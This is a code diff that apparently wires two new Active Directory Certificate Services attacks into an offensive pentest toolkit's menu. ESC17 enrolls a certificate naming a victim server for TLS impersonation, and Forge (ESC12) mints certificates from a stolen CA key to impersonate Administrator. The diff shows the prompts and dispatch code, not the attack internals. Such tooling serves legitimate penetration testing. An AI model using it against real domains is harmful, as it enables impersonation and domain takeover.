@@ -16,8 +16,10 @@ use crate::attacks::coerce::{coerce, CoerceArgs, CoercePipe};
 use crate::attacks::dcsync::{dcsync, DcsyncArgs};
 use crate::attacks::dns::{dns as attack_dns, DnsAction, DnsArgs as AttackDnsArgs};
 use crate::attacks::esc1::{esc1, Esc1Args};
+use crate::attacks::esc17::{esc17, Esc17Args};
 use crate::attacks::esc4::{esc4, Esc4Args};
 use crate::attacks::exec_pack::{exec_cmd, wmiexec_cmd, ExecArgs};
+use crate::attacks::forge::{forge, ForgeArgs};
 use crate::attacks::gmsa::{gmsa, GmsaArgs};
 use crate::attacks::golden::{golden, GoldenArgs};
 use crate::attacks::laps::{laps, LapsArgs};
@@ -83,6 +85,8 @@ enum Action {
     Unconstrained,
     Shadowcred,
     Esc4,
+    Esc17,
+    Forge,
     Badsuccessor,
     Dcshadow,
     Constrained,
@@ -127,7 +131,7 @@ const CATEGORIES: &[(&str, &[(&str, Action)])] = &[
                 Action::AdcsEnum,
             ),
             (
-                "ESC (registry) — ESC6/7/10/11/16 over MS-RRP",
+                "ESC (registry) — ESC6/7/10/11/12/16 over MS-RRP",
                 Action::EnumEsc,
             ),
             (
@@ -218,6 +222,14 @@ const CATEGORIES: &[(&str, &[(&str, Action)])] = &[
             (
                 "ESC4 — flip a cert template's flags → ESC1-vulnerable",
                 Action::Esc4,
+            ),
+            (
+                "ESC17 — AD CS cert enroll (dNSName SAN → server-auth / TLS impersonation)",
+                Action::Esc17,
+            ),
+            (
+                "Forge (ESC12) — mint a cert from a recovered CA cert+key",
+                Action::Forge,
             ),
             (
                 "BadSuccessor (2025) — dMSA that succeeds a Domain Admin",
@@ -1596,6 +1608,63 @@ async fn dispatch(action: &Action, s: &Session) -> Result<()> {
             })
             .await
         }
+        Action::Esc17 => {
+            let ca: String = Input::new()
+                .with_prompt("CA name (e.g. corp-CA)")
+                .interact_text()?;
+            let template: String = Input::new()
+                .with_prompt("Template (enrollee-supplies-subject + Server-Auth EKU)")
+                .default("WebServer".to_string())
+                .interact_text()?;
+            let dns: String = Input::new()
+                .with_prompt("Victim TLS service FQDN (dNSName SAN, e.g. wsus.corp.local)")
+                .default(format!("wsus.{}", s.domain))
+                .interact_text()?;
+            esc17(Esc17Args {
+                auth: crate::shared_args::SmbAuth {
+                    host: s.dc.clone(),
+                    domain: s.netbios(),
+                    user: s.username.clone(),
+                    password: s.password.expose().clone(),
+                },
+                ca,
+                template,
+                dns,
+                out: std::env::temp_dir()
+                    .join("adh_esc17.crt")
+                    .to_string_lossy()
+                    .into_owned(),
+            })
+            .await
+        }
+        Action::Forge => {
+            let ca_cert: String = Input::new()
+                .with_prompt("CA certificate path (DER or PEM)")
+                .interact_text()?;
+            let ca_key: String = Input::new()
+                .with_prompt("CA private key path (PKCS#8/#1 PEM)")
+                .interact_text()?;
+            let upn: String = Input::new()
+                .with_prompt("UPN to impersonate via SAN")
+                .default(format!("Administrator@{}", s.domain))
+                .interact_text()?;
+            let sid: String = Input::new()
+                .with_prompt("Target objectSid for KB5014754 mapping (empty = skip)")
+                .allow_empty(true)
+                .interact_text()?;
+            forge(ForgeArgs {
+                ca_cert,
+                ca_key,
+                upn: Some(upn),
+                subject: None,
+                sid: if sid.is_empty() { None } else { Some(sid) },
+                out: std::env::temp_dir()
+                    .join("adh_forged.crt")
+                    .to_string_lossy()
+                    .into_owned(),
+            })
+            .await
+        }
         Action::Badsuccessor => {
             let target: String = Input::new()
                 .with_prompt("Victim sAMAccountName to succeed (usually a Domain Admin)")
@@ -2067,6 +2136,8 @@ fn action_name(action: &Action) -> &'static str {
         Action::Unconstrained => "Unconstrained delegation",
         Action::Shadowcred => "Shadow credentials",
         Action::Esc4 => "ESC4",
+        Action::Esc17 => "ESC17",
+        Action::Forge => "Forge (ESC12)",
         Action::Badsuccessor => "BadSuccessor",
         Action::Dcshadow => "DCShadow detector",
         Action::Constrained => "Constrained delegation",
@@ -2107,6 +2178,7 @@ fn action_mode(action: &Action) -> &'static str {
         | Action::Asktgt
         | Action::KerbPkinit
         | Action::KerbU2uNt
+        | Action::Forge
         | Action::GppDecrypt => "credential / validation",
         Action::Capture
         | Action::Poison
@@ -2119,6 +2191,7 @@ fn action_mode(action: &Action) -> &'static str {
         | Action::Constrained
         | Action::Esc1
         | Action::Esc4
+        | Action::Esc17
         | Action::Golden
         | Action::Silver
         | Action::Pth
@@ -2143,9 +2216,12 @@ fn action_proof_hint(action: &Action) -> &'static str {
         Action::Laps => "local admin password",
         Action::Asktgt | Action::Golden | Action::Silver | Action::Pth => "ticket / ccache output",
         Action::Exec | Action::Wmiexec | Action::Winrm | Action::Mssql => "command output",
-        Action::Relay | Action::Esc1 | Action::Esc4 | Action::Shadowcred => {
-            "LDAP or certificate proof"
-        }
+        Action::Relay
+        | Action::Esc1
+        | Action::Esc4
+        | Action::Esc17
+        | Action::Forge
+        | Action::Shadowcred => "LDAP or certificate proof",
         Action::Dcsync | Action::Secretsdump => "replicated or dumped secret material",
         _ => "stdout / stderr proof in the run output",
     }
@@ -2154,9 +2230,12 @@ fn action_proof_hint(action: &Action) -> &'static str {
 fn action_write_hint(action: &Action) -> &'static str {
     match action {
         Action::Guided => "writes reports if you export them",
-        Action::Asktgt | Action::Golden | Action::Silver | Action::Esc1 => {
-            "may write ccache or certificate artifacts"
-        }
+        Action::Asktgt
+        | Action::Golden
+        | Action::Silver
+        | Action::Esc1
+        | Action::Esc17
+        | Action::Forge => "may write ccache or certificate artifacts",
         Action::Capture
         | Action::Poison
         | Action::Relay
